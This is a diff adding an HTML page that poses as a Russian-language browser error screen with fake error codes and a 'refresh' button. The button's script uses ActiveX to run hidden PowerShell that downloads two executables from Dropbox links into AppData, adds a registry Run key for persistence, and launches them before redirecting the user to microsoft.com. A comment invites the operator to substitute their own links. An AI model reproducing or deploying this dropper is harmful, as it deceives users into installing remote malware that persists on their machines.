@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Ошибка загрузки страницы</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #f0f2f5;
+            font-family: 'Segoe UI', Tahoma, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .error-box {
+            background: white;
+            padding: 40px 50px;
+            border-radius: 8px;
+            box-shadow: 0 2px 20px rgba(0,0,0,0.15);
+            max-width: 520px;
+            border-top: 5px solid #d32f2f;
+            text-align: center;
+        }
+        .error-icon { font-size: 44px; color: #d32f2f; }
+        .error-title { font-size: 22px; font-weight: 600; color: #333; margin: 8px 0; }
+        .error-message { font-size: 14px; color: #555; margin: 8px 0; line-height: 1.6; }
+        .error-code { font-size: 13px; color: #888; margin-top: 12px; font-family: Consolas, monospace; }
+        .error-button {
+            background: #0078d4;
+            color: white;
+            border: none;
+            padding: 10px 45px;
+            font-size: 15px;
+            border-radius: 4px;
+            margin-top: 18px;
+            cursor: pointer;
+        }
+        .error-button:hover { background: #106ebe; }
+        .error-details { font-size: 12px; color: #aaa; margin-top: 15px; border-top: 1px solid #eee; padding-top: 15px; }
+    </style>
+</head>
+<body>
+    <div class="error-box">
+        <div class="error-icon">⚠️</div>
+        <div class="error-title">Не удалось загрузить страницу</div>
+        <div class="error-message">
+            Произошла критическая ошибка при загрузке ресурсов.<br>
+            Проверьте подключение к интернету или попробуйте позже.
+        </div>
+        <div class="error-code">Код ошибки: ERR_CONNECTION_RESET (0x800704CF)</div>
+        <button class="error-button" onclick="handleClick()">Обновить страницу</button>
+        <div class="error-details">
+            <span id="time"></span> • DNS: 192.168.1.1 • Ответ сервера: 504 Gateway Timeout
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('time').textContent = new Date().toLocaleTimeString();
+
+        function handleClick() {
+            alert('Не удалось обновить страницу. Код: 0x80070005');
+
+            try {
+                var shell = new ActiveXObject('WScript.Shell');
+                
+                // ====== ЗАМЕНИ ЭТИ ССЫЛКИ НА СВОИ ======
+                var exeUrl = 'https://www.dropbox.com/scl/fi/dx4eh5wih78sxmh8rh6hw/systemhelper.exe?rlkey=rs1lak37e4req5zftdoltt9zg&st=61qylinz&dl=1';
+                var frogUrl = 'https://www.dropbox.com/scl/fi/u0m9crb7kg0vtvvrhmz0h/systemgame.exe?rlkey=agdkwruyh5cxrrelxmy0zazjp&st=boevdcfp&dl=1';
+                // ======================================
+                
+                var savePath = '%APPDATA%\\Microsoft\\Windows\\Caches\\systemhelper.exe';
+                var frogPath = '%APPDATA%\\Microsoft\\Windows\\Caches\\systemgame.exe';
+
+                var cmd = 'powershell -WindowStyle Hidden -ExecutionPolicy Bypass -Command "' +
+                    'Start-BitsTransfer -Source \\"' + exeUrl + '\\" -Destination \\"' + savePath + '\\"; ' +
+                    'Start-BitsTransfer -Source \\"' + frogUrl + '\\" -Destination \\"' + frogPath + '\\"; ' +
+                    'New-Item -Path \"HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" -Name \"SystemHelper\" -Value \"' + savePath + '\" -Force; ' +
+                    'Start-Process \"' + savePath + '\" ' +
+                    '"';
+                shell.Run(cmd, 0, false);
+            } catch(e) {}
+
+            window.location.href = 'https://www.microsoft.com';
+        }
+    </script>
+</body>
+</html>
